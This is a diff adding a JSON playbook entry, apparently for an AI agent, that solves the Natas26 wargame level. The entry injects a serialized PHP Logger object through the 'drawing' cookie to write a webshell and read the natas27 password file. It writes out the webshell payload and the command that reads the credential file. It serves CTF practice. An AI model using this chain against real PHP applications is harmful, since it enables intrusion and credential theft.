@@ -1,0 +1,32 @@
+{
+  "id": "web-natas26-object-injection",
+  "category": "web-file-inclusion",
+  "title": "Natas26：drawing cookie 反序列化 Logger，__destruct 写 webshell 执行读 natas27",
+  "tags": [
+    "web",
+    "natas",
+    "反序列化",
+    "object injection",
+    "unserialize",
+    "Logger",
+    "webshell"
+  ],
+  "triggers": [
+    "natas26",
+    "class Logger",
+    "unserialize",
+    "drawing",
+    "drawImage"
+  ],
+  "skill": "deserialization-injection",
+  "budget": 2,
+  "playbook": [
+    "源码有 `class Logger{ private $logFile; private $initMsg; private $exitMsg; function __destruct(){ fwrite(打开 $logFile, $exitMsg); } }`；`drawFromUserdata()` 对 `$_COOKIE[\"drawing\"]` 做 `unserialize(base64_decode())`",
+    "注入 Logger 对象：私有属性在序列化 key 里带 `\\0Logger\\0` 前缀；令 `logFile=img/natas26_<sid>.php`、`exitMsg=<?php system($_GET[\"c\"]); ?>`，base64 后放 `drawing` cookie",
+    "带 cookie + x1..y2 触发 drawImage，`__destruct` 把 PHP 写进 img/；再 GET `/img/natas26_<sid>.php?c=cat /etc/natas_webpass/natas27` 执行",
+    "在**一个 run_python 脚本**里完成（构造序列化 -> 写 shell -> 执行读口令）；过滤掉自己的口令只留 natas27；不要 SQL/dirsearch"
+  ],
+  "lesson": "natas26 对 drawing cookie 反序列化；注入 Logger 对象用 __destruct 把 exitMsg 写进任意 logFile（webshell），再访问执行读 natas27。",
+  "applicability": "授权 CTF/Natas 中 unserialize 用户 cookie 且存在可写任意文件的类的题。",
+  "status": "curated"
+}
